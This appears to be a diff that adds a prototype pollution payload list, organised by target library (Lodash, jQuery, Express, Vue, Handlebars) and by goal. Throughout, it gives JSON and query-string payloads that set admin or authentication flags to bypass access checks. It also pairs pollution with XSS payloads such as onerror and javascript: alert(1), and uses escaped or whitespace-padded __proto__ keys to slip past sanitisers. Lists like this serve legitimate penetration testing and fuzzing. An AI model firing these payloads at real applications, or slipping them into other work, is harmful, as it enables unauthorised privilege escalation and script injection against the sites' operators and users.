@@ -1,0 +1,202 @@
+# ============================================================
+# Prototype Pollution Payloads
+# ============================================================
+# Covers: Client-side PP, Server-side PP (Express, Lodash,
+#         jQuery, Merger, jQuery-UI, etc.)
+# ============================================================
+
+# ----------------------------------------------------------
+# BASIC PROTOTYPE POLLUTION (__proto__)
+# ----------------------------------------------------------
+{"__proto__":{"test":"value"}}
+{"__proto__":{"polluted":true}}
+{"__proto__":{"admin":true}}
+{"__proto__":{"isAdmin":true}}
+{"__proto__":{"role":"admin"}}
+{"__proto__":{"auth":"bypass"}}
+x[__proto__]=test
+x[__proto__][test]=value
+x[__proto__][polluted]=true
+x[__proto__][admin]=true
+x[__proto__][isAdmin]=true
+x[__proto__][auth]=bypass
+
+# ----------------------------------------------------------
+# CONSTRUCTOR PROTOTYPE POLLUTION
+# ----------------------------------------------------------
+{"constructor":{"prototype":{"test":"value"}}}
+{"constructor":{"prototype":{"polluted":true}}}
+{"constructor":{"prototype":{"admin":true}}}
+{"constructor":{"prototype":{"isAdmin":true}}}
+{"constructor":{"prototype":{"role":"admin"}}}
+{"constructor":{"prototype":{"auth":"bypass"}}}
+x[constructor][prototype][test]=value
+x[constructor][prototype][polluted]=true
+x[constructor][prototype][admin]=true
+x[constructor][prototype][isAdmin]=true
+x[constructor][prototype][auth]=bypass
+
+# ----------------------------------------------------------
+# __proto__ MULTI-LEVEL POLLUTION
+# ----------------------------------------------------------
+{"__proto__":{"__proto__":{"test":"value"}}}
+{"__proto__":{"__proto__":{"polluted":true}}}
+{"constructor":{"prototype":{"constructor":{"prototype":{"test":"value"}}}}}
+
+# ----------------------------------------------------------
+# LODASH - KNOWN VULNERABLE PATHS
+# ----------------------------------------------------------
+{"__proto__":{"polluted":true}}
+{"constructor":{"prototype":{"polluted":true}}}
+lodash.merge({}, JSON.parse('{"__proto__":{"polluted":true}}'))
+lodash.defaultsDeep({}, JSON.parse('{"__proto__":{"polluted":true}}'))
+
+# ----------------------------------------------------------
+# JQUERY - KNOWN VULNERABLE PATHS
+# ----------------------------------------------------------
+$.extend(true, {}, JSON.parse('{"__proto__":{"polluted":true}}'))
+$.extend({}, JSON.parse('{"__proto__":{"polluted":true}}'))
+{"__proto__":{"url":"javascript:alert(1)"}}
+{"__proto__":{"script":"javascript:alert(1)"}}
+{"__proto__":{"data":"javascript:alert(1)"}}
+{"__proto__":{"globalEval":true}}
+
+# ----------------------------------------------------------
+# EXPRESS / BODY-PARSER
+# ----------------------------------------------------------
+{"__proto__":{"polluted":true}}
+{"__proto__":{"json":{"polluted":true}}}
+{"constructor":{"prototype":{"polluted":true}}}
+
+# ----------------------------------------------------------
+# MERGE FUNCTIONS (Object.assign / spread)
+# ----------------------------------------------------------
+{"__proto__":{"polluted":true}}
+{"constructor":{"prototype":{"polluted":true}}}
+{"__proto__":{"__proto__":{"polluted":true}}}
+
+# ----------------------------------------------------------
+# SERVER-SIDE PROTOTYPE POLLUTION (VIA JSON)
+# ----------------------------------------------------------
+# Content-Type: application/json
+{"__proto__":{"admin":true}}
+{"__proto__":{"auth":"bypass"}}
+{"__proto__":{"isAdmin":true}}
+{"__proto__":{"role":"admin"}}
+{"__proto__":{"permissions":["admin"]}}
+{"__proto__":{"access":"full"}}
+{"__proto__":{"isAuthenticated":true}}
+
+# ----------------------------------------------------------
+# SERVER-SIDE PROTOTYPE POLLUTION (VIA QUERY STRING)
+# ----------------------------------------------------------
+x[__proto__][admin]=true
+x[__proto__][auth]=bypass
+x[__proto__][isAdmin]=true
+x[__proto__][role]=admin
+__proto__[admin]=true
+__proto__[auth]=bypass
+__proto__[isAdmin]=true
+__proto__[role]=admin
+constructor[prototype][admin]=true
+constructor[prototype][isAdmin]=true
+
+# ----------------------------------------------------------
+# VUE.JS PROTOTYPE POLLUTION
+# ----------------------------------------------------------
+{"__proto__":{"isAdmin":true}}
+{"__proto__":{"$options":{"polluted":true}}}
+{"__proto__":{"$attrs":{"polluted":true}}}
+{"__proto__":{"$listeners":{"polluted":true}}}
+{"__proto__":{"__ob__":{"polluted":true}}}
+
+# ----------------------------------------------------------
+# HANDLEBARS / TEMPLATE ENGINE POLLUTION
+# ----------------------------------------------------------
+{"__proto__":{"constructor":{"prototype":{"polluted":true}}}}
+{"__proto__":{"prototype":{"polluted":true}}}
+{"__proto__":{"type":"Object","subType":"Polluted"}}
+
+# ----------------------------------------------------------
+# CLIENT-SIDE PP VIA DOM
+# ----------------------------------------------------------
+# Input fields with name attribute pollution:
+# <input name="__proto__[polluted]" value="true">
+# <input name="constructor[prototype][polluted]" value="true">
+# <input name="__proto__[admin]" value="true">
+# <input name="__proto__[isAdmin]" value="true">
+
+# ----------------------------------------------------------
+# PP + XSS COMBINATION
+# ----------------------------------------------------------
+{"__proto__":{"innerHTML":"<img src=x onerror=alert(1)>"}}
+{"__proto__":{"innerHTML":"<svg/onload=alert(1)>"}}
+{"__proto__":{"src":"javascript:alert(1)"}}
+{"__proto__":{"href":"javascript:alert(1)"}}
+{"__proto__":{"srcdoc":"<script>alert(1)</script>"}}
+{"__proto__":{"onerror":"alert(1)"}}
+{"__proto__":{"onload":"alert(1)"}}
+{"__proto__":{"onclick":"alert(1)"}}
+{"__proto__":{"onmouseover":"alert(1)"}}
+{"constructor":{"prototype":{"innerHTML":"<img src=x onerror=alert(1)>"}}}
+
+# ----------------------------------------------------------
+# PP - CONFIG OVERRIDE
+# ----------------------------------------------------------
+{"__proto__":{"env":"production"}}
+{"__proto__":{"debug":true}}
+{"__proto__":{"log":true}}
+{"__proto__":{"silent":true}}
+{"__proto__":{"noDeprecation":true}}
+{"__proto__":{"config":{"polluted":true}}}
+{"__proto__":{"allowDiskUse":true}}
+{"__proto__":{"useCache":true}}
+{"__proto__":{"cache":{"polluted":true}}}
+
+# ----------------------------------------------------------
+# PP - SECURITY BYPASS
+# ----------------------------------------------------------
+{"__proto__":{"isAdmin":true}}
+{"__proto__":{"isLoggedIn":true}}
+{"__proto__":{"isAuthenticated":true}}
+{"__proto__":{"authenticated":true}}
+{"__proto__":{"admin":true}}
+{"__proto__":{"role":"admin"}}
+{"__proto__":{"permissions":["*"]}}
+{"__proto__":{"access":"admin"}}
+{"__proto__":{"token":"bypass"}}
+{"__proto__":{"session":"injected"}}
+{"__proto__":{"valid":true}}
+{"constructor":{"prototype":{"isAdmin":true}}}
+{"constructor":{"prototype":{"admin":true}}}
+{"constructor":{"prototype":{"role":"admin"}}}
+{"constructor":{"prototype":{"valid":true}}}
+
+# ----------------------------------------------------------
+# PP - OBJECT SPREAD BYPASS
+# ----------------------------------------------------------
+{"__proto__":{"admin":true}}
+{"__proto__":{"isAdmin":true}}
+{"__proto__":{"role":"admin"}}
+# Object.assign(target, source) with polluted source
+
+# ----------------------------------------------------------
+# PP - SANITIZATION BYPASS (SPECIAL KEYS)
+# ----------------------------------------------------------
+{"__proto__":{"polluted":true}}
+{"constructor.prototype.polluted":true}
+{"__proto__["test"]":"value"}
+{"__proto__\t":{"polluted":true}}
+{"__proto__\n":{"polluted":true}}
+{"__proto__\r":{"polluted":true}}
+{"\u005f\u005fproto\u005f\u005f":{"polluted":true}}
+{"\u005f\u005fproto\u005f\u005f\u0000":{"polluted":true}}
+{"__pro__":"unused","__proto__":{"polluted":true}}
+{"constructor[prototype][polluted]":true}
+
+# ----------------------------------------------------------
+# PP - JSON PATH POLLUTION (VIA SCHEMAS / DIRECTIVES)
+# ----------------------------------------------------------
+{"__proto__":{"polluted":true}}
+{"constructor":{"prototype":{"polluted":true}}}
+# Test all nested assignment patterns
